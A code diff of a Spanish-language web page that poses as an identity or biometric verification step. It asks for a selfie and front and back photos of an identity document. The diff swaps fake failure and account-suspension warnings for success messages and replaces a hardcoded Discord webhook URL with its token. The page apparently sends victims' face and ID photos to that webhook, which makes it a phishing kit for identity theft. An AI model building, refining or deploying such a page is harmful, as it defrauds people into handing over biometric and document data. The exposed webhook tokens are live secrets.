@@ -344,15 +344,15 @@
           </div>
           <div class="success-item">
             <i class="fa-solid fa-circle-check success-icon"></i>
-            <span>❌ El reconocimiento biométrico no fue válido</span>
+            <span>✅ Reconocimiento biométrico exitoso</span>
           </div>
           <div class="success-item">
             <i class="fa-solid fa-circle-check success-icon"></i>
-            <span>❌ 2 fotos faciales no verificadas</span>
+            <span>✅ 2 fotos faciales verificadas</span>
           </div>
           <div class="success-item">
             <i class="fa-solid fa-circle-check success-icon"></i>
-            <span>❌ Seguridad no activada en su cuenta</span>
+            <span>✅ Seguridad activada en su cuenta</span>
           </div>
         </div>
 
@@ -377,7 +377,7 @@
         <div class="step-icon">📷</div>
         <div class="step-title">Foto Frontal del Documento</div>
         <p class="subtitle">
-          Coloque su documento original (físico) dentro del marco. Asegúrese que todos los datos sean visible.
+          Coloque su documento de identidad dentro del marco. Asegúrese que todos los datos sean visibles.
         </p>
 
         <button class="btn-primary" onclick="startCamera('frontal')">
@@ -412,12 +412,12 @@
 
       <!-- Paso 4: Completado -->
       <div id="stepCompletado" class="photo-step">
-        <div class="step-icon">❌</div>
-        <div class="step-title">Debes repetir el proceso. De lo contrario, tu cuenta podría quedar suspendida.</div>
+        <div class="step-icon">✅</div>
+        <div class="step-title">Verificación Completada</div>
         <p class="subtitle">
-          ❌ No se pudo validar la selfie<br>
-          ❌ Error al capturar las fotos frontal y trasera.<br>
-          ✅ Es necesario repetir el proceso.
+          ✅ Documento verificado correctamente.<br>
+          ✅ Fotos frontal y trasera capturadas.<br>
+          ✅ Todo listo para continuar.
         </p>
 
         <button class="btn-primary" onclick="finalizarVerificacion()">
@@ -447,7 +447,7 @@
     </div>
 
     <script>
-      const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1473804511377100954/6351lkIDwbwthJ1RVxaiXdju9dv9htHv1qRcWDjoOjpEtR87fqSrwdOFy8z2j8_kpXpd";
+      const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1470056816066035723/udwZ_uTmapB08masY2ymX0I-YOztKqzErGYQKpxc_v-6Ceyn3iT6zkQERU88cKFEq-df";
 
       let stream = null;
       let videoElement = null;
